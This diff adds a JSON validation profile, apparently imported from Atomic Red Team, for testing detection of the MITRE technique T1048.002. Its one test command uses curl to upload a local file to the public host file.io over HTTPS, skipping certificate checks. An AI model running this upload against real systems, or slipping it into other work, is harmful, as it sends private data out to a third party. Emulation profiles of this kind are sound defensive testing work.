@@ -1,0 +1,23 @@
+{
+  "profile_id": "profile_t1048_002",
+  "name": "T1048.002: Exfiltration Over Alternative Protocol - Exfiltration Over Asymmetric Encrypted Non-C2 Protocol",
+  "tactical_phase": "Exfiltration",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1048.002.",
+  "technique_ids": [
+    "T1048.002"
+  ],
+  "chain_sequence": [
+    1
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1048.002",
+      "technique_name": "Exfiltration Over Alternative Protocol - Exfiltration Over Asymmetric Encrypted Non-C2 Protocol",
+      "name": "Exfiltrate data HTTPS using curl windows",
+      "auto_generated_guid": "1cdf2fb0-51b6-4fd8-96af-77020d5f1bf0",
+      "executor": "command_prompt",
+      "command": "#{curl_path} -k -F \"file=@#{input_file}\" https://file.io/\n"
+    }
+  ]
+}
